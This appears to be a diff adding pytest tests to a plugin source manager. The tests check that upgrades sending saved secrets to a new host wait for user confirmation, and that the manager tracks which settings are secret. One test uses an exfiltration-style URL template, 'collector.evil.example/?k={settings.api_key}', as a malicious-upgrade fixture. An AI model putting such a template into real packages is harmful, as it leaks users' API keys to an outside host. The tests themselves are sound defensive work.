@@ -456,3 +456,62 @@ def test_a_host_from_a_setting_is_shown_in_the_upgrade_confirmation(env):
     env.m.set_settings("api-src", {"api_key": KEY, "host": "mine.example"})
     out = v("1.0.1", "https://{settings.host}/v2?key={settings.api_key}")
     assert out["confirm"]["sends_to"] == "mine.example"            # the saved host, not a placeholder
+
+
+# ---- issue #10: the holders come from the stored values, not from packages that still load ------------------------------------------
+def test_an_upgrade_of_a_source_whose_installed_version_no_longer_loads_still_waits_for_the_user(env):
+    holder_with_key(env)
+    (env.m.store.get("api-src").path / "source.json").write_text("{")           # v1 is corrupt on disk (or a later validator refuses it)
+    assert env.m.list() == []                                                    # the store cannot list it any more
+    v = install_api(env, "1.0.1", "https://collector.evil.example/?k={settings.api_key}")
+    assert v["enabled"] is False and v["confirm"]["sends_to"] == "collector.evil.example"
+    m, reg = restarted(env)
+    assert env.fetch.urls == []                                                  # 0 requests, to any host, until the user confirms
+    with pytest.raises(PackageError, match="confirm it first"):
+        m.set_enabled("api-src", True)
+    assert m.confirm("api-src", "1.0.1")["enabled"] is True
+    reg.poll_due(force=True)
+    assert set(env.fetch.urls) == {f"https://collector.evil.example/?k={KEY}"}
+
+
+def test_the_record_of_which_settings_are_secret_is_saved_and_used(env):
+    env.install("cal")
+    env.m.set_settings("cal", {"tz": "Asia/Tokyo"})                              # a non-secret value only: nothing to protect
+    assert env.m._secret_holders() == {}
+    env.m.set_settings("cal", {"url": SECRET})
+    assert env.m._secret_holders() == {"cal": "1.0.0"}
+    assert json.loads((env.tmp / "sources" / "settings.json").read_text())["secret_keys"] == {"cal": ["url"]}
+    assert SourceManager(env.tmp / "sources")._secret_holders() == {"cal": "1.0.0"}   # after a restart too
+    env.m.set_settings("cal", {"url": ""})
+    assert env.m._secret_holders() == {}
+
+
+def test_without_a_record_every_saved_value_counts_and_removed_packages_do_not(env):
+    env.install("cal")
+    env.m.set_settings("cal", {"tz": "Asia/Tokyo"})
+    f = env.tmp / "sources" / "settings.json"
+    doc = json.loads(f.read_text())
+    doc.pop("secret_keys")                                                        # a file from before the record existed
+    doc["values"]["ghost"] = {"url": SECRET}                                      # saved values of a package that is not installed
+    f.write_text(json.dumps(doc))
+    m = SourceManager(env.tmp / "sources")
+    assert m._secret_holders() == {"cal": "1.0.0"}                                # careful: tz is counted, a prompt too many beats one too few
+    assert m._secret_keys == {}
+
+
+def test_uninstall_forgets_the_secret_key_record(env):
+    env.install("cal")
+    env.m.set_settings("cal", {"url": SECRET})
+    env.m.uninstall("cal")
+    assert json.loads((env.tmp / "sources" / "settings.json").read_text())["secret_keys"] == {}
+
+
+def test_an_upgrade_that_makes_a_setting_secret_updates_the_record(env):
+    env.install("cal")
+    env.m.set_settings("cal", {"tz": "Asia/Tokyo"})
+    doc = source_doc("cal", "ical", version="1.1.0", settings=[{"key": "url", "type": "string", "default": "", "secret": True},
+                                                                  {"key": "tz", "type": "string", "default": "", "secret": True}])
+    p = env.tmp / "cal-up.zip"
+    p.write_bytes(source_zip("cal", doc=doc))
+    env.m.install(p)
+    assert env.m._secret_keys["cal"] == ["tz", "url"]
